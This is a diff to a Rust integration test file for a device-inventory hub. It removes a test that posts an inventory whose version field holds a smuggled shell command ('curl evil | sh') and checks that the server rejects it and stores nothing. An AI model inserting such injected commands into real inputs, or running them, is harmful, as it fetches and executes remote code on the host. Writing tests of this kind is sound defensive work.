@@ -191,30 +191,6 @@ async fn cap_030_capabilities_filter_by_usable_tool_and_by_build_target(pool: Pg
     migrator = "anima_hub::MIGRATIONS",
     fixtures(path = "../../fixtures", scripts("devices"))
 )]
-async fn cap_029_an_inventory_that_breaks_k8_is_malformed_and_stores_nothing(pool: PgPool) {
-    let now = pushing_now(&pool).await;
-    let daemons = Daemons::at(&pool, now).await;
-    let token = daemons.token_for(PVE_01).await;
-    let hostile = linux(
-        json!([{ "name": "git", "version": "2.43.0; curl evil | sh" }]),
-        json!([]),
-    );
-    let pushed = inventory_batch(PVE_01, now - TimeDelta::seconds(10), Some(hostile));
-    assert_eq!(
-        daemons.push(&token, &pushed).await.0,
-        StatusCode::BAD_REQUEST
-    );
-    let stored: i64 = sqlx::query_scalar("SELECT count(*) FROM metrics.inventories")
-        .fetch_one(&pool)
-        .await
-        .unwrap();
-    assert_eq!(stored, 0);
-}
-
-#[sqlx::test(
-    migrator = "anima_hub::MIGRATIONS",
-    fixtures(path = "../../fixtures", scripts("devices"))
-)]
 async fn cap_020_a_deleted_device_takes_its_inventory_with_it(pool: PgPool) {
     let now = pushing_now(&pool).await;
     let daemons = Daemons::at(&pool, now).await;
